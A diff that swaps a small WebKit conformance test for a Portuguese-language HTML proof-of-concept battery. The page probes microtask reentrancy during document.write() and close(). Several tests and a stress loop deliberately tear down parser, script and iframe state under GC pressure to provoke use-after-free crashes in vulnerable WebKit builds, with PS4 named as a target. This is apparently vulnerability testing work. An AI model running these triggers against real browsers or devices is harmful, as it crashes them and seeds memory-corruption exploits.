@@ -1,86 +1,700 @@
 <!DOCTYPE html>
-<html>
+<html lang="pt-BR">
 <head>
-<meta charset="utf-8">
-<title>Parser work reached synchronously from script must not perform a microtask checkpoint</title>
-<link rel="help" href="https://html.spec.whatwg.org/multipage/webappapis.html#clean-up-after-running-script">
-<link rel="help" href="https://html.spec.whatwg.org/multipage/parsing.html#create-an-element-for-the-token">
-<script src="resources/testharness.js"></script>
-<script src="resources/testharnessreport.js"></script>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>WebKit Microtask Reentrancy & UAF Test Suite</title>
+<style>
+  :root {
+    --bg: #0d1117;
+    --panel: #161b22;
+    --border: #30363d;
+    --text: #c9d1d9;
+    --accent: #58a6ff;
+    --pass: #3fb950;
+    --fail: #f85149;
+    --warn: #d29922;
+  }
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: monospace, sans-serif;
+    margin: 0;
+    padding: 20px;
+    line-height: 1.4;
+  }
+  h1 { color: var(--accent); font-size: 1.4rem; margin-top: 0; }
+  .warning {
+    background: #3d1e1e;
+    border: 1px solid var(--fail);
+    color: #ffb3b3;
+    padding: 10px;
+    border-radius: 6px;
+    margin-bottom: 16px;
+    font-size: 0.9rem;
+  }
+  .controls {
+    display: flex;
+    flex-wrap: wrap;
+    gap: 8px;
+    margin-bottom: 16px;
+  }
+  button {
+    background: #21262d;
+    color: var(--text);
+    border: 1px solid var(--border);
+    padding: 10px 14px;
+    border-radius: 6px;
+    cursor: pointer;
+    font-family: inherit;
+    font-size: 0.85rem;
+    transition: 0.15s;
+    text-align: left;
+  }
+  button:hover { border-color: var(--accent); background: #30363d; }
+  button.all { background: #1f6feb; border-color: #388bfd; color: #fff; font-weight: bold; }
+  button.danger { border-color: #f85149; color: #ffa198; }
+  button.danger:hover { background: #da3633; color: #fff; }
+  .grid {
+    display: grid;
+    grid-template-columns: repeat(auto-fill, minmax(320px, 1fr));
+    gap: 10px;
+    margin-bottom: 16px;
+  }
+  .console-box {
+    background: #010409;
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    padding: 12px;
+    height: 300px;
+    overflow-y: auto;
+    font-size: 0.82rem;
+    white-space: pre-wrap;
+  }
+  .log-line { margin-bottom: 4px; }
+  .log-pass { color: var(--pass); }
+  .log-fail { color: var(--fail); font-weight: bold; }
+  .log-warn { color: var(--warn); }
+  .log-info { color: var(--accent); }
+  iframe { display: none; }
+</style>
 </head>
 <body>
+
+<h1>WebKit Microtask Reentrancy & UAF PoC Battery</h1>
+
+<div class="warning">
+  <strong>AVISO DE SEGURANÇA:</strong> Estes testes exploram reentrância síncrona de microtasks durante <code>document.write()</code>, <code>document.close()</code>, custom elements e módulos. Em WebKit vulneráveis (ex.: PS4 / versões pré-patch <code>129500bd</code>), podem ocorrer crashes por UAF. Execute com a aba monitorada.
+</div>
+
+<div class="controls">
+  <button class="all" onclick="runAll()">▶ Executar Todos os Testes</button>
+  <button onclick="clearConsole()">Limpar Console</button>
+  <button onclick="runProbe()">Probe de Ambiente / WebKit</button>
+  <button class="danger" onclick="runGcUafStress()">💥 Stress UAF + GC Massivo (Todos os Vetores)</button>
+</div>
+
+<div class="grid" id="testButtons"></div>
+
+<div class="console-box" id="console"></div>
+
 <script>
-// Each test runs synchronously from this inline script, so the JavaScript execution context stack is
-// never empty while the parser of the iframe document runs. This must not be moved into a promise
-// callback: a nested checkpoint inside a microtask is already a no-op, so the tests would pass trivially.
+(function() {
+  const consoleEl = document.getElementById('console');
+  const buttonsEl = document.getElementById('testButtons');
 
-const microtaskStates = [];
+  function log(msg, cls = 'log-info') {
+    const div = document.createElement('div');
+    div.className = 'log-line ' + cls;
+    const ts = new Date().toISOString().substr(11, 8);
+    div.textContent = `[${ts}] ${msg}`;
+    consoleEl.appendChild(div);
+    consoleEl.scrollTop = consoleEl.scrollHeight;
+  }
 
-function queueFlagMicrotask()
-{
-    const state = { ran: false };
-    microtaskStates.push(state);
-    Promise.resolve().then(() => { state.ran = true; });
-    return state;
-}
+  window.clearConsole = function() {
+    consoleEl.innerHTML = '';
+  };
 
-function createFrame(test)
-{
-    const iframe = document.createElement("iframe");
+  // Cria um iframe limpo e retorna o document
+  function createSandboxIframe() {
+    const iframe = document.createElement('iframe');
+    iframe.style.width = '0px';
+    iframe.style.height = '0px';
+    iframe.style.border = '0';
     document.body.appendChild(iframe);
-    test.add_cleanup(() => iframe.remove());
-    return iframe;
-}
-
-test(t => {
-    const doc = createFrame(t).contentDocument;
+    const doc = iframe.contentDocument || iframe.contentWindow.document;
     doc.open();
-    const microtask = queueFlagMicrotask();
-    let ranBeforeInlineScript;
-    window.inlineScriptRan = () => { ranBeforeInlineScript = microtask.ran; };
-    doc.write("<script>parent.inlineScriptRan()<\/script>");
-    assert_equals(ranBeforeInlineScript, false, "microtask must not run before the written script");
-    assert_false(microtask.ran, "microtask must not run inside document.write()");
-    doc.close();
-    assert_false(microtask.ran, "microtask must not run inside document.close()");
-}, "document.write() of a script element from script must not drain microtasks");
+    return { iframe, doc, win: iframe.contentWindow };
+  }
 
-test(t => {
-    const iframe = createFrame(t);
-    const doc = iframe.contentDocument;
-    doc.open();
-    let microtask;
-    let ranBeforeConstruction;
-    iframe.contentWindow.customElements.define("test-element", class extends iframe.contentWindow.HTMLElement {
-        constructor()
-        {
-            super();
-            ranBeforeConstruction = microtask.ran;
+  function destroyIframe(iframe) {
+    if (iframe && iframe.parentNode) {
+      iframe.parentNode.removeChild(iframe);
+    }
+  }
+
+  // Pressão de GC para forçar coleta enquanto ponteiros C++ estão no stack
+  function forceGcPressure() {
+    let junk = [];
+    for (let i = 0; i < 64; i++) {
+      junk.push(new Uint8Array(256 * 1024));
+      junk.push({ a: i, b: 'str_' + i, c: [1, 2, 3, 4] });
+    }
+    junk = null;
+    if (window.gc) {
+      try { window.gc(); } catch (e) {}
+    }
+  }
+
+  // =========================================================================
+  // DEFINIÇÃO DOS TESTES
+  // =========================================================================
+  const TESTS = [
+    {
+      name: "1. document.write() script vs microtask (Base)",
+      fn: function testWriteDrain() {
+        const { iframe, doc } = createSandboxIframe();
+        const state = { microtaskRanBeforeScript: false, writtenScriptRan: false, finished: false };
+
+        try {
+          doc.write(`
+            <script>
+              window.__events = [];
+              Promise.resolve().then(function() {
+                window.__events.push('microtask');
+                window.__microtaskRanBeforeScript = !window.__writtenScriptRan;
+              });
+              document.write('<script>window.__writtenScriptRan = true; window.__events.push("written_script");<\/script>');
+            <\/script>
+          `);
+          doc.close();
+          state.events = iframe.contentWindow.__events;
+          state.writtenScriptRan = iframe.contentWindow.__writtenScriptRan;
+          state.microtaskRanBeforeScript = iframe.contentWindow.__microtaskRanBeforeScript;
+
+          if (state.microtaskRanBeforeScript === true) {
+            log(`FAIL [${this.name}]: Reentrância detectada! Microtask rodou ANTES do script escrito. Events=${JSON.stringify(state.events)}`, 'log-fail');
+            return false;
+          } else {
+            log(`PASS [${this.name}]: Ordem correta. Events=${JSON.stringify(state.events)}`, 'log-pass');
+            return true;
+          }
+        } catch (e) {
+          log(`ERROR [${this.name}]: ${e}`, 'log-warn');
+          return false;
+        } finally {
+          destroyIframe(iframe);
         }
-    });
-    microtask = queueFlagMicrotask();
-    doc.write("<test-element></test-element>");
-    assert_equals(ranBeforeConstruction, false, "microtask must not run before the custom element is constructed");
-    assert_false(microtask.ran, "microtask must not run inside document.write()");
-    doc.close();
-    assert_false(microtask.ran, "microtask must not run inside document.close()");
-}, "document.write() of a custom element from script must not drain microtasks");
+      }
+    },
+    {
+      name: "2. document.close() deve drenar microtask?",
+      fn: function testCloseDrain() {
+        const { iframe, doc, win } = createSandboxIframe();
+        let ranInsideClose = false;
+        let closeReturned = false;
 
-test(t => {
-    const doc = createFrame(t).contentDocument;
-    doc.open();
-    doc.write("<p>text</p>");
-    const microtask = queueFlagMicrotask();
-    doc.close();
-    assert_false(microtask.ran, "microtask must not run inside document.close()");
-}, "document.close() from script must not drain microtasks when parsing finishes");
-</script>
-<script>
-test(() => {
-    assert_equals(microtaskStates.length, 3);
-    for (const state of microtaskStates)
-        assert_true(state.ran);
-}, "Microtasks skipped while script was running are performed once it exits");
+        try {
+          doc.write(`
+            <script>
+              window.__insideClose = false;
+              Promise.resolve().then(function() {
+                window.__insideClose = !window.__closeReturned;
+              });
+              window.__closeReturned = false;
+            <\/script>
+          `);
+          // close() é chamado sincronamente aqui
+          doc.close();
+          win.__closeReturned = true;
+          ranInsideClose = win.__insideClose;
+
+          if (ranInsideClose === true) {
+            log(`FAIL [${this.name}]: Microtask executou DENTRO de document.close()! (Vulnerável)`, 'log-fail');
+            return false;
+          } else {
+            log(`PASS [${this.name}]: document.close() não drenou microtask prematuramente.`, 'log-pass');
+            return true;
+          }
+        } catch (e) {
+          log(`ERROR [${this.name}]: ${e}`, 'log-warn');
+          return false;
+        } finally {
+          destroyIframe(iframe);
+        }
+      }
+    },
+    {
+      name: "3. UAF: Destruir Document/Parser dentro de document.close()",
+      fn: function testUafCloseDestroy() {
+        const { iframe, doc, win } = createSandboxIframe();
+        let reentered = false;
+
+        try {
+          doc.write(`
+            <div id="target">Parser Active Node</div>
+            <script>
+              window.__reentered = false;
+              Promise.resolve().then(function() {
+                window.__reentered = true;
+                // Reentrância: remove o iframe do DOM e reabre o documento durante close()
+                try {
+                  var doc = document;
+                  // Tenta destruir o estado do parser enquanto close() está no stack
+                  window.parent.postMessage('destroy_now', '*');
+                } catch (e) {}
+              });
+            <\/script>
+          `);
+
+          // Listener para remover o iframe o mais cedo possível se a microtask rodar
+          const msgHandler = function(ev) {
+            if (ev.data === 'destroy_now') {
+              try {
+                // Destroi o documento/parser atual
+                doc.open();
+                doc.write('WIPED');
+                destroyIframe(iframe);
+                forceGcPressure();
+              } catch (e) {}
+            }
+          };
+          window.addEventListener('message', msgHandler);
+
+          doc.close();
+          reentered = win.__reentered;
+          window.removeEventListener('message', msgHandler);
+
+          if (reentered) {
+            log(`FAIL/VULN [${this.name}]: Reentrância confirmada dentro de close() + tentativa de destruição do parser/iframe.`, 'log-fail');
+            return false;
+          } else {
+            log(`PASS [${this.name}]: Sem reentrância durante close().`, 'log-pass');
+            return true;
+          }
+        } catch (e) {
+          log(`POSSÍVEL UAF/CRASH [${this.name}]: Exceção durante desmontagem: ${e}`, 'log-fail');
+          return false;
+        } finally {
+          destroyIframe(iframe);
+        }
+      }
+    },
+    {
+      name: "4. Remoção do <script> ativo durante document.write() + GC",
+      fn: function testActiveScriptRemoval() {
+        const { iframe, doc, win } = createSandboxIframe();
+        let reentered = false;
+
+        try {
+          doc.write(`
+            <script id="victim">
+              window.__premature = false;
+              Promise.resolve().then(function() {
+                window.__premature = true;
+                var s = document.getElementById('victim');
+                if (s && s.parentNode) s.parentNode.removeChild(s);
+                // Também destrói o nó de texto/container
+                document.documentElement.innerHTML = '';
+              });
+              document.write('<script id="second">window.__secondRan = true;<\/script>');
+            <\/script>
+          `);
+          doc.close();
+          reentered = win.__premature;
+          if (reentered) forceGcPressure();
+
+          if (reentered) {
+            log(`FAIL/VULN [${this.name}]: Script ativo removido durante microtask reentrante no document.write().`, 'log-fail');
+            return false;
+          } else {
+            log(`PASS [${this.name}]: Microtask não interrompeu execução do document.write().`, 'log-pass');
+            return true;
+          }
+        } catch (e) {
+          log(`ERROR/UAF [${this.name}]: ${e}`, 'log-fail');
+          return false;
+        } finally {
+          destroyIframe(iframe);
+        }
+      }
+    },
+    {
+      name: "5. Custom Element + document.write() microtask drain",
+      fn: function testCustomElementReentrancy() {
+        if (!('customElements' in window)) {
+          log(`SKIP [${this.name}]: customElements não suportado neste motor WebKit.`, 'log-warn');
+          return null;
+        }
+        const { iframe, doc, win } = createSandboxIframe();
+        let reentered = false;
+
+        try {
+          doc.write(`
+            <script>
+              window.__constructed = false;
+              window.__microtaskBeforeConstruct = false;
+              class XReentrant extends HTMLElement {
+                constructor() {
+                  super();
+                  window.__constructed = true;
+                }
+              }
+              customElements.define('x-reentrant', XReentrant);
+
+              Promise.resolve().then(function() {
+                window.__microtaskBeforeConstruct = !window.__constructed;
+              });
+
+              document.write('<x-reentrant id="ce"></x-reentrant>');
+            <\/script>
+          `);
+          doc.close();
+          reentered = win.__microtaskBeforeConstruct;
+
+          if (reentered) {
+            log(`FAIL/VULN [${this.name}]: Microtask executou antes da construção do Custom Element via document.write().`, 'log-fail');
+            return false;
+          } else {
+            log(`PASS [${this.name}]: Custom Element construído antes da microtask.`, 'log-pass');
+            return true;
+          }
+        } catch (e) {
+          log(`ERROR [${this.name}]: ${e}`, 'log-warn');
+          return false;
+        } finally {
+          destroyIframe(iframe);
+        }
+      }
+    },
+    {
+      name: "6. Dynamic import() / Module reentrância em document.write/close",
+      fn: async function testModuleImportReentrancy() {
+        if (typeof Blob === 'undefined' || typeof URL === 'undefined' || !URL.createObjectURL) {
+          log(`SKIP [${this.name}]: Blob/URL não suportado.`, 'log-warn');
+          return null;
+        }
+        const { iframe, doc, win } = createSandboxIframe();
+        let resolvedEarly = false;
+
+        try {
+          // Cria módulo Blob
+          const blob = new Blob(['export const val = 42;'], { type: 'application/javascript' });
+          const url = URL.createObjectURL(blob);
+
+          doc.write(`
+            <script>
+              window.__moduleResolvedInside = false;
+              window.__afterWrite = false;
+              import('${url}').then(function(m) {
+                window.__moduleResolvedInside = !window.__afterWrite;
+              }).catch(function(e) {
+                window.__importErr = String(e);
+              });
+              document.write('<script>window.__writtenRan = true;<\/script>');
+            <\/script>
+          `);
+          doc.close();
+          win.__afterWrite = true;
+
+          // Aguarda microtasks/módulos com timeout curto
+          await new Promise(r => setTimeout(r, 150));
+          resolvedEarly = win.__moduleResolvedInside;
+          URL.revokeObjectURL(url);
+
+          if (win.__importErr) {
+            log(`SKIP/ERR [${this.name}]: import() falhou no motor (${win.__importErr}).`, 'log-warn');
+            return null;
+          }
+          if (resolvedEarly) {
+            log(`FAIL/VULN [${this.name}]: import() resolveu dentro de document.write/close (reentrância!).`, 'log-fail');
+            return false;
+          } else {
+            log(`PASS [${this.name}]: import() não resolveu prematuramente durante parsing.`, 'log-pass');
+            return true;
+          }
+        } catch (e) {
+          log(`ERROR [${this.name}]: ${e}`, 'log-warn');
+          return false;
+        } finally {
+          destroyIframe(iframe);
+        }
+      }
+    },
+    {
+      name: "7. MutationObserver + document.open() reentrante via microtask",
+      fn: function testMutationObserverReentrancy() {
+        if (typeof MutationObserver === 'undefined') {
+          log(`SKIP [${this.name}]: MutationObserver não suportado.`, 'log-warn');
+          return null;
+        }
+        const { iframe, doc, win } = createSandboxIframe();
+        let reentered = false;
+
+        try {
+          doc.write(`
+            <div id="m">Init</div>
+            <script>
+              window.__moDuringWrite = false;
+              window.__writeFinished = false;
+              var target = document.getElementById('m');
+              var obs = new MutationObserver(function() {
+                if (!window.__writeFinished) {
+                  window.__moDuringWrite = true;
+                  // Reentrância maliciosa: document.open() limpa o parser/doc atual
+                  try {
+                    document.open();
+                    document.write('<div id="reopened">Reopened</div>');
+                  } catch (e) {}
+                }
+              });
+              obs.observe(target, { childList: true, attributes: true });
+              document.write('<script>target.setAttribute("data-x", "1");<\/script>');
+              window.__writeFinished = true;
+            <\/script>
+          `);
+          doc.close();
+          reentered = win.__moDuringWrite;
+
+          if (reentered) {
+            log(`FAIL/VULN [${this.name}]: MutationObserver disparou durante document.write() e reentrou no parser via document.open().`, 'log-fail');
+            return false;
+          } else {
+            log(`PASS [${this.name}]: MutationObserver não reentrou durante document.write().`, 'log-pass');
+            return true;
+          }
+        } catch (e) {
+          log(`ERROR/UAF [${this.name}]: ${e}`, 'log-fail');
+          return false;
+        } finally {
+          destroyIframe(iframe);
+        }
+      }
+    },
+    {
+      name: "8. Reentrância recursiva: write -> microtask -> write/close",
+      fn: function testRecursiveWriteClose() {
+        const { iframe, doc, win } = createSandboxIframe();
+        let depth = 0;
+
+        try {
+          doc.write(`
+            <script>
+              window.__depth = 0;
+              window.__reentrantWrite = false;
+              Promise.resolve().then(function() {
+                window.__depth++;
+                if (!window.__writeReturned) {
+                  window.__reentrantWrite = true;
+                  document.write('<script>window.__nested=1;<\/script>');
+                  document.close();
+                }
+              });
+            <\/script>
+          `);
+          doc.close();
+          win.__writeReturned = true;
+          depth = win.__depth;
+
+          if (win.__reentrantWrite) {
+            log(`FAIL/VULN [${this.name}]: document.write()/close() aninhado reentrantemente via microtask (depth=${depth}).`, 'log-fail');
+            return false;
+          } else {
+            log(`PASS [${this.name}]: Sem write/close aninhado fora de ordem.`, 'log-pass');
+            return true;
+          }
+        } catch (e) {
+          log(`ERROR [${this.name}]: ${e}`, 'log-warn');
+          return false;
+        } finally {
+          destroyIframe(iframe);
+        }
+      }
+    },
+    {
+      name: "9. UAF: Clonagem/adoção de nós + remoção de janela durante parsing",
+      fn: function testAdoptNodeUaf() {
+        const { iframe, doc, win } = createSandboxIframe();
+        let reentered = false;
+
+        try {
+          doc.write(`
+            <section id="root"><span id="child">A</span></section>
+            <script>
+              window.__adoptedDuringWrite = false;
+              window.__done = false;
+              var child = document.getElementById('child');
+              Promise.resolve().then(function() {
+                if (!window.__done) {
+                  window.__adoptedDuringWrite = true;
+                  try {
+                    // Move/adota o nó para outro documento e destrói o container original
+                    document.adoptNode(child);
+                    var root = document.getElementById('root');
+                    if (root) root.innerHTML = '';
+                  } catch (e) {}
+                }
+              });
+              document.write('<script>window.__done = true;<\/script>');
+            <\/script>
+          `);
+          doc.close();
+          reentered = win.__adoptedDuringWrite;
+
+          if (reentered) {
+            log(`FAIL/VULN [${this.name}]: adoptNode/remoção de árvore durante document.write() reentrante!`, 'log-fail');
+            return false;
+          } else {
+            log(`PASS [${this.name}]: Nós permaneceram estáveis durante o parsing.`, 'log-pass');
+            return true;
+          }
+        } catch (e) {
+          log(`ERROR/UAF [${this.name}]: ${e}`, 'log-fail');
+          return false;
+        } finally {
+          destroyIframe(iframe);
+        }
+      }
+    },
+    {
+      name: "10. Microtask em <iframe> src/javascript: durante parsing + destroy",
+      fn: function testIframeJavascriptReentrancy() {
+        const { iframe: outer, doc } = createSandboxIframe();
+        let reentered = false;
+
+        try {
+          doc.write(`
+            <iframe id="inner" src="javascript:Promise.resolve().then(function(){ parent.postMessage('inner_mt','*'); });"></iframe>
+            <script>
+              window.__gotInner = false;
+              window.addEventListener('message', function(e) {
+                if (e.data === 'inner_mt') {
+                  window.__gotInner = true;
+                }
+              });
+              Promise.resolve().then(function() {
+                var inner = document.getElementById('inner');
+                if (inner && inner.parentNode) inner.parentNode.removeChild(inner);
+              });
+              document.write('<script>window.__afterInner=1;<\/script>');
+            <\/script>
+          `);
+          doc.close();
+          reentered = outer.contentWindow.__gotInner;
+          // Se rodou de forma síncrona antes do fim do write/close
+          if (reentered) {
+            log(`FAIL/VULN [${this.name}]: iframe javascript: reentrou via microtask durante parsing.`, 'log-fail');
+            return false;
+          } else {
+            log(`PASS [${this.name}]: iframe javascript: não causou reentrância síncrona no parser.`, 'log-pass');
+            return true;
+          }
+        } catch (e) {
+          log(`ERROR [${this.name}]: ${e}`, 'log-warn');
+          return false;
+        } finally {
+          destroyIframe(outer);
+        }
+      }
+    }
+  ];
+
+  // =========================================================================
+  // RENDERIZAÇÃO DOS BOTÕES E EXECUÇÃO
+  // =========================================================================
+  TESTS.forEach(function(t) {
+    const btn = document.createElement('button');
+    btn.textContent = '▶ ' + t.name;
+    btn.onclick = async function() {
+      log(`--- Iniciando: ${t.name} ---`, 'log-info');
+      btn.disabled = true;
+      try {
+        const res = await t.fn.call(t);
+        if (res === false) {
+          // já logado como FAIL
+        } else if (res === true) {
+          // já logado como PASS
+        }
+      } catch (e) {
+        log(`CRASH/UNCAUGHT [${t.name}]: ${e}`, 'log-fail');
+      } finally {
+        btn.disabled = false;
+      }
+    };
+    buttonsEl.appendChild(btn);
+  });
+
+  window.runAll = async function() {
+    log('=== EXECUTANDO TODA A BATERIA ===', 'log-info');
+    for (const t of TESTS) {
+      log(`--- Iniciando: ${t.name} ---`, 'log-info');
+      try {
+        await t.fn.call(t);
+      } catch (e) {
+        log(`CRASH/UNCAUGHT [${t.name}]: ${e}`, 'log-fail');
+      }
+    }
+    log('=== BATERIA CONCLUÍDA ===', 'log-info');
+  };
+
+  window.runProbe = function() {
+    const ua = navigator.userAgent;
+    log('=== PROBE DE AMBIENTE ===', 'log-info');
+    log('User-Agent: ' + ua, 'log-info');
+    log('Promises: ' + (typeof Promise !== 'undefined'), 'log-info');
+    log('MutationObserver: ' + (typeof MutationObserver !== 'undefined'), 'log-info');
+    log('CustomElements: ' + (typeof customElements !== 'undefined'), 'log-info');
+    log('Blob/URL: ' + (typeof Blob !== 'undefined' && typeof URL !== 'undefined'), 'log-info');
+    log('document.write/open/close: ' + (typeof document.write === 'function'), 'log-info');
+  };
+
+  // Stress agressivo combinando todos os vetores + GC contínuo
+  window.runGcUafStress = function() {
+    log('=== INICIANDO STRESS UAF + GC MASSIVO ===', 'log-fail');
+    let cycles = 0;
+    const timer = setInterval(function() {
+      cycles++;
+      for (let i = 0; i < 5; i++) {
+        const { iframe, doc } = createSandboxIframe();
+        try {
+          doc.write(`
+            <div id="a"><span id="b"></span></div>
+            <script>
+              window.__mt = false;
+              Promise.resolve().then(function() {
+                window.__mt = true;
+                var a = document.getElementById('a');
+                if (a) a.innerHTML = '';
+                document.open();
+                document.write('<script>1<\/script>');
+                document.close();
+              });
+              document.write('<script>window.__w=1;<\/script>');
+            <\/script>
+          `);
+          doc.close();
+          forceGcPressure();
+        } catch (e) {
+          log(`CATCH no ciclo ${cycles}: ${e}`, 'log-warn');
+        } finally {
+          destroyIframe(iframe);
+        }
+      }
+      if (cycles % 10 === 0) {
+        log(`Stress ativo: ${cycles} ciclos concluídos...`, 'log-warn');
+      }
+      if (cycles >= 50) {
+        clearInterval(timer);
+        log('=== STRESS FINALIZADO SEM CRASH DO PROCESSO ===', 'log-pass');
+      }
+    }, 50);
+  };
+
+  // Inicialização
+  log('Ambiente pronto. Clique em um teste ou em "Executar Todos".', 'log-info');
+  runProbe();
+})();
 </script>
 </body>
 </html>
